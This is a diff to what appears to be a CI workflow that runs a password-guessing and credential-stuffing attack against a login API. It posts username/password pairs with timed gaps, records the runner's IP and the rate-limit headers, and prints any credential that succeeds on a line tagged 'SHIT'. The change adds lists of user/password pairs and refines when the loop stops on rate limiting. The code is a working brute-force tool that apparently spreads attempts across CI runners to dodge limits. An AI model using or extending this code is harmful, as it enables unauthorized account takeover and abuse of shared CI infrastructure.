@@ -3,7 +3,7 @@ on:
   workflow_dispatch:
     inputs:
       jobs:
-        description: JSON array of [tag, username, pw1, pw2, ...]
+        description: JSON array of [tag, username, pw1, ...] or [tag, [[user,pw],...]]
         required: true
       gap:
         description: seconds between sequential attempts in one job
@@ -28,7 +28,11 @@ jobs:
           python3 - <<'PY'
           import json, os, time, urllib.request, urllib.error
           item = json.loads(os.environ["ITEM"])
-          tag = str(item[0]); user = str(item[1]); pws = [str(x) for x in item[2:]]
+          tag = str(item[0])
+          if isinstance(item[1], list):
+              picks = [[str(p[0]), str(p[1])] for p in item[1]]
+          else:
+              user = str(item[1]); picks = [[user, str(x)] for x in item[2:]]
           try: gap = float(os.environ.get("GAP") or "1.4")
           except Exception: gap = 1.4
           UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
@@ -37,9 +41,8 @@ jobs:
               ip = urllib.request.urlopen("https://api.ipify.org", timeout=15).read().decode().strip()
           except Exception:
               ip = "iperr"
-          print("SIP " + json.dumps({"tag": tag, "ip": ip}), flush=True)
-          t0 = time.time()
-          for i, pw in enumerate(pws):
+          print("SIP " + json.dumps({"tag": tag, "ip": ip, "n": len(picks), "t": round(time.time(), 3)}), flush=True)
+          for i, (user, pw) in enumerate(picks):
               if i:
                   time.sleep(gap)
               data = json.dumps({"username": user, "password": pw}).encode()
@@ -57,14 +60,14 @@ jobs:
               except Exception as e:
                   txt = "ERR " + str(e)[:150]
               rec = {"tag": tag, "i": i, "u": user, "pw": pw, "code": code, "ms": int((time.time() - ts) * 1000),
-                     "body": txt[:400], "ip": ip, "ts": time.strftime("%H:%M:%S", time.gmtime()),
+                     "t": round(ts, 3), "body": txt[:400], "ip": ip,
                      "rl_limit": hd.get("ratelimit-limit", ""), "rl_rem": hd.get("ratelimit-remaining", ""),
-                     "rl_reset": hd.get("ratelimit-reset", "")}
+                     "rl_reset": hd.get("ratelimit-reset", ""), "rid": hd.get("x-railway-request-id", "")}
               print("SRES " + json.dumps(rec, ensure_ascii=False), flush=True)
               if code == 200:
                   print("SHIT " + json.dumps({"tag": tag, "i": i, "u": user, "pw": pw, "body": txt}, ensure_ascii=False), flush=True)
                   break
-              if code == 429:
+              if code == 429 and "Too many login attempts" in txt:
                   break
-          print("SDONE " + json.dumps({"tag": tag, "ip": ip, "elapsed": int(time.time() - t0)}), flush=True)
+          print("SDONE " + json.dumps({"tag": tag, "ip": ip, "t": round(time.time(), 3)}), flush=True)
           PY
